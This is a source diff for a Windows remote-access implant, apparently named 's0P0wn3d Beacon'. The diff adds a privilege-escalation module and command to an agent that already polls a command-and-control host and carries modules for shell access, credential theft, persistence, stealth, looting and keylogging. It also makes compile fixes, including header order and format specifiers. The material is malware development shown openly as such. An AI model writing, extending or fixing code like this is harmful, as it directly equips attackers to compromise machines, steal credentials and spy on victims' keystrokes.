@@ -15,8 +15,8 @@
  */
 
 #define _WIN32_WINNT 0x0601
-#include <windows.h>
 #include <winsock2.h>
+#include <windows.h>
 #include <objbase.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -33,6 +33,7 @@
 #include "rdp.h"
 #include "loot.h"
 #include "keylog.h"
+#include "privesc.h"
 
 #pragma comment(lib, "ws2_32.lib")
 #pragma comment(lib, "ole32.lib")
@@ -76,7 +77,7 @@ static void get_system_info(char *out, size_t out_size)
     OSVERSIONINFOA osvi;
     osvi.dwOSVersionInfoSize = sizeof(osvi);
     GetVersionExA(&osvi);
-    snprintf(os_ver, sizeof(os_ver), "Windows %u.%u (build %u)",
+    snprintf(os_ver, sizeof(os_ver), "Windows %lu.%lu (build %lu)",
              osvi.dwMajorVersion, osvi.dwMinorVersion, osvi.dwBuildNumber);
 
     char agent_path[1024] = "";
@@ -455,6 +456,9 @@ static void dispatch_command(const command_t *cmd,
         if (len == 0)
             snprintf(output, output_size, "keylog: (empty)\n");
 
+    } else if (strcmp(cmd->cmd, CMD_PRIVESC) == 0) {
+        privesc_scan(output, output_size);
+
     } else {
         snprintf(output, output_size, "unknown_cmd: %s\n", cmd->cmd);
     }
@@ -518,7 +522,7 @@ static void beacon_loop(void)
         if (cJSON_IsNumber(seq_json))
             cmd.seq = (int)seq_json->valuedouble;
 
-        if (cmd.cmd == CMD_NONE || strcmp(cmd.cmd, CMD_NONE) == 0) {
+        if (cmd.cmd[0] == '\0' || strcmp(cmd.cmd, CMD_NONE) == 0) {
             cJSON_Delete(root);
             Sleep(POLL_INTERVAL * 1000);
             continue;
@@ -567,15 +571,15 @@ int main(void)
     memset(&g_state, 0, sizeof(g_state));
     generate_session_id(g_state.session_id, sizeof(g_state.session_id));
 
-    printf("[agent] ═══════════════════════════════════════════\n");
-    printf("[agent]  s0P0wn3d Beacon — M5 (Extended)\n");
-    printf("[agent] ═══════════════════════════════════════════\n");
+    printf("[agent] =============================================\n");
+    printf("[agent]  s0P0wn3d Beacon -- M5 (Extended)\n");
+    printf("[agent] =============================================\n");
     printf("[agent] session: %s\n", g_state.session_id);
     printf("[agent] target:  %s:%d\n", C2_HOST, C2_PORT);
     printf("[agent] crypto:  RSA-2048-OAEP + AES-256-CBC\n");
     printf("[agent] modules: shell, creds, persist, stealth,\n");
-    printf("[agent]          rdp, loot, keylog\n");
-    printf("[agent] ═══════════════════════════════════════════\n");
+    printf("[agent]          rdp, loot, keylog, privesc\n");
+    printf("[agent] =============================================\n");
 
     beacon_loop();
 
